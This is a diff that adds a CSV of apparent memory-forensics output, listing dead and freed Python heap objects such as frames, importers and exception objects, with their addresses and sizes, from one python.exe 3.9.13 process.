@@ -1,0 +1,1832 @@
+TreeDepth,PID,Process,Version,Address,State,Heap,SizeClass,Type,Preview
+0,180,python.exe,3.9.13,0x27cdac03440,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdac03640,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdac079a0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdac07b80,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdac07d60,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdac0a1f0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac0a3a0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac0a550,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac0a700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac0a8b0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac0aa60,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac0ac10,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac0adc0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac317f0,dead,pymalloc,32,FrozenImporter,
+0,180,python.exe,3.9.13,0x27cdac32770,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac327c0,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32810,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32860,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac328b0,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32900,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32950,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac329a0,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac329f0,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32a40,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32a90,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32ae0,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32b30,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32b80,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32bd0,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac32c20,dead,pymalloc,80,MemoryError,
+0,180,python.exe,3.9.13,0x27cdac389c0,dead,pymalloc,16,Incomplete,
+0,180,python.exe,3.9.13,0x27cdac38be0,dead,pymalloc,16,_json.Encoder,
+0,180,python.exe,3.9.13,0x27cdac3c360,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdac3c810,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdac3ccc0,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdac40200,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdac403c0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdac40580,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdac40740,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdac40900,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdac40ac0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdac40e40,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdac47040,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac471e0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac47380,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac47520,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac476c0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac47860,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac47a00,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac47ba0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac47d40,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac5b080,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdac5b0d0,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdac5b120,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdac5b170,dead,pymalloc,80,FrozenImporter,
+0,180,python.exe,3.9.13,0x27cdac5b1c0,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdac60040,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdac60210,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdac603e0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdac605b0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdac60950,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdac60b20,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdac60cf0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdac62040,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdac62230,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdac62420,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdac62610,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdac629f0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdac62be0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdac62dd0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdac65170,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdac65350,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdac65990,dead,pymalloc,80,FrozenImporter,
+0,180,python.exe,3.9.13,0x27cdac67040,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac671f0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac67550,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac678b0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac67a60,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac67c10,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac67dc0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdac6c380,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac6c520,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac6c6c0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac6c860,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac6ca00,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac6cba0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac6cd40,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdac82170,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdac8be90,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdac8c220,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdac8c9a0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdac8cb80,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdac8cd60,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdac8d0d0,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdac8f9e0,dead,pymalloc,80,nt.DirEntry,
+0,180,python.exe,3.9.13,0x27cdac91e40,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdac9f080,dead,pymalloc,80,FrozenImporter,
+0,180,python.exe,3.9.13,0x27cdaca03c0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdaca0580,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdaca0740,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdaca0900,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdaca0ac0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdaca2710,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdaca4480,dead,pymalloc,64,slice,
+0,180,python.exe,3.9.13,0x27cdaca73b0,dead,pymalloc,80,IncrementalEncoder,
+0,180,python.exe,3.9.13,0x27cdaca9040,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdaca91f0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdaca93a0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdaca9550,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdaca9700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdaca98b0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdaca9dc0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdacab040,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacab210,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacab3e0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacab5b0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacab780,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacab950,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacabb20,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacabcf0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacb5040,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdacb5220,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdacb5400,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdacb57c0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdacb5b80,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdacb5d60,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdacb7520,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdacb76c0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdacb7860,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdacb7a00,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdacb7ba0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdacb7d40,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdacc3440,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdacd4900,dead,pymalloc,80,IncrementalEncoder,
+0,180,python.exe,3.9.13,0x27cdacd4ee0,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdace1490,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdace2200,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdace2580,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdace2740,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdace2900,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdace2ac0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdace2e40,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdace6040,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdace6230,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdace6420,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdace6610,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdace6800,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdace6be0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdacec210,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacec3e0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacec5b0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacec780,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacec950,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacecb20,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdaceccf0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdacf9ea0,dead,pymalloc,48,str,
+0,180,python.exe,3.9.13,0x27cdacffc10,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdad00cc0,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdad00e50,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdad24040,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdad241f0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdad243a0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdad24550,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdad24700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdad248b0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdad29040,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdad293c0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdad29580,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdad29740,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdad29900,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdad29ac0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb1bb040,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb1bb220,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb1bb400,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb1bb5e0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb1bb7c0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb1bb9a0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb1bbd60,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb1bc350,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb1bf040,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb1bf3e0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb1bf5b0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb1bf780,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb1bf950,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb1bfb20,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb1bfcf0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb1c0040,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb1c0520,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb1c0860,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb1c0a00,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb1c0ba0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb1c1a40,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdb1c1c40,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdb3e2040,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb3e2230,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb3e2420,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb3e2610,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb3e29f0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb3e8040,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb3e8220,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb3e8400,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb3e85e0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb3e87c0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb3e8b80,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb3f53a0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb3f5550,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb3f5700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb3f58b0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb3f5c10,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb3f5dc0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb3f7200,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb3f73c0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb3f7580,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb3f7900,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb3f7ac0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb406080,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb40a210,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb40a3e0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb40a5b0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb40ab20,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb40acf0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb416040,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb416520,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb416860,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb416a00,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb416ba0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb416d40,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb41cc40,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdb435200,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdb43b080,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb44af80,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb450580,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb451040,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb451420,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb4519f0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb451be0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb451dd0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb456040,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb4567c0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb456b80,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb456d60,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb4653f0,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb467580,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb467740,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb467ac0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb467c80,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb467e40,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb46bd00,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb46f040,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb46f1f0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb46f3a0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb46f550,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb46f700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb46fa60,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb46fc10,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb46fdc0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb482040,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdb482240,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdb482840,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdb482c40,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdb483040,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb4831f0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb4833a0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb483550,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb483700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb4838b0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb483a60,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb483c10,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb484680,dead,pymalloc,64,list,len=3 [0]=<0x27cdd7b6b80>
+0,180,python.exe,3.9.13,0x27cdb484bc0,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdb484c80,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb484dc0,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb485040,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb490fb0,dead,pymalloc,32,int,3631
+0,180,python.exe,3.9.13,0x27cdb4c1040,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdb4c11d0,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdb4c14f0,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdb4d76c0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb4d7860,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb4d7d40,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb4e6700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb4e6c10,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb51df80,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb528420,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb528610,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb528800,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb528dd0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb53bd50,free,pymalloc,176,_io.BufferedReader,
+0,180,python.exe,3.9.13,0x27cdb53ef80,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb541040,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb541210,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb5413e0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb5415b0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb541780,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb541cf0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb542040,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb5421e0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb542380,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb542520,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb5426c0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb542860,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb542a00,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb543040,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb5431f0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb5433a0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb543550,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb543700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb5438b0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb54b520,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb54b6c0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb54ba00,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb54bd40,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb54f040,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb54f1e0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb54f380,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb54f860,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb54fa00,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb54fba0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb54fd40,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb551030,dead,pymalloc,256,str,"""module 'atexit' has no attribute '__path__'ializing'\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00"""
+0,180,python.exe,3.9.13,0x27cdb553220,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb5535e0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb5539a0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb55b210,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb570580,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb570740,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb570900,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb570ac0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb570c80,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb577ed0,dead,pymalloc,32,_struct.unpack_iterator,
+0,180,python.exe,3.9.13,0x27cdb582a60,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb582c10,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb589500,dead,pymalloc,112,PicklingError,
+0,180,python.exe,3.9.13,0x27cdb58f620,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb7d1bc0,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb7d5e40,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb7de7f0,dead,pymalloc,32,zlib.Decompress,
+0,180,python.exe,3.9.13,0x27cdb7ec280,dead,pymalloc,64,traceback,
+0,180,python.exe,3.9.13,0x27cdb7f29a0,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdb7f2cc0,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdb7f2e50,dead,pymalloc,400,frame,
+0,180,python.exe,3.9.13,0x27cdb821490,dead,pymalloc,80,BuiltinImporter,
